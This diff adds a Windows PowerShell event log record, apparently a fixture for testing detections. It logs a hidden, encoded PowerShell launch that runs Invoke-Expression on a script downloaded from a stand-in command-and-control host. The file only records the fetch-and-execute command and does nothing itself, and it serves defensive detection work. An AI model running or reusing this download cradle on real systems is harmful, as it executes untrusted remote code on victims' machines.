@@ -1,0 +1,40 @@
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-PowerShell" Guid="{a0c1853b-5c40-4b15-8766-3cf1c58f985a}" />
+    <EventID>4103</EventID>
+    <Version>1</Version>
+    <Level>4</Level>
+    <Task>106</Task>
+    <Opcode>20</Opcode>
+    <Keywords>0x0</Keywords>
+    <TimeCreated SystemTime="2026-12-15T09:14:04.5000000Z" />
+    <EventRecordID>3302</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="6812" ThreadID="7716" />
+    <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+    <Computer>WS-FIN-07.corp.example</Computer>
+    <Security UserID="S-1-5-21-1004336348-1177238915-682003330-1104" />
+  </System>
+  <EventData>
+    <Data Name="ContextInfo">        Severity = Informational
+        Host Name = ConsoleHost
+        Host Version = 5.1.22621.3672
+        Host ID = 3b4f0a2e-0000-4c4c-8d8d-0123456789ab
+        Host Application = powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgA
+        Engine Version = 5.1.22621.3672
+        Runspace ID = 7c1d2e3f-0000-4e4e-9f9f-0123456789ab
+        Pipeline ID = 1
+        Command Name = Invoke-Expression
+        Command Type = Cmdlet
+        Script Name = 
+        Command Path = 
+        Sequence Number = 16
+        User = CORP\alice
+        Connected User = 
+        Shell ID = Microsoft.PowerShell
+</Data>
+    <Data Name="UserData"></Data>
+    <Data Name="Payload">CommandInvocation(Invoke-Expression): "Invoke-Expression"
+ParameterBinding(Invoke-Expression): name="Command"; value="(New-Object Net.WebClient).DownloadString('https://c2.badcdn.example/a.ps1')"</Data>
+  </EventData>
+</Event>
